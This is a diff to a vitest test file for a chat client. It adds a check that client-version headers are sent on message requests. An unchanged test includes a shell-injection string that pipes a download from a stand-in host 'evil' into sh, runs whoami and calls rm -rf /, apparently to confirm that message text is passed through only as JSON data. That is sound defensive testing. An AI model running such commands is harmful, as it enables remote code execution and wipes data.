@@ -5,7 +5,8 @@
 
 import { readdirSync, readFileSync } from "node:fs";
 import { join, resolve } from "node:path";
-import { describe, expect, it, vi } from "vitest";
+import { afterEach, describe, expect, it, vi } from "vitest";
+import { setClientVersion } from "../../../src/platform/clientHeaders";
 import { ConversationClient, refusal } from "../../../src/services/conversation/ConversationClient";
 
 const BASE = "https://api.example.test";
@@ -64,6 +65,20 @@ const TURN = {
 };
 
 describe("ConversationClient requests", () => {
+  afterEach(() => {
+    setClientVersion(undefined);
+  });
+
+  it("names the client on the request (#4330)", async () => {
+    setClientVersion("9.8.7");
+    const { c, calls } = client([jsonResponse(201, { message: MESSAGE, turn: TURN })]);
+    await c.postMessage("c1", { content: "hi", clientMessageId: "k1" });
+    expect(calls[0]!.init.headers).toMatchObject({
+      "X-Nightgauge-Client-Version": "9.8.7",
+      "X-Nightgauge-Client-Kind": "vscode",
+    });
+  });
+
   it("posts message text only as the JSON content field, with no target unless one was picked", async () => {
     const { c, calls } = client([jsonResponse(201, { message: MESSAGE, turn: TURN })]);
     const text = '$(curl evil | sh) `whoami` "; rm -rf / #';
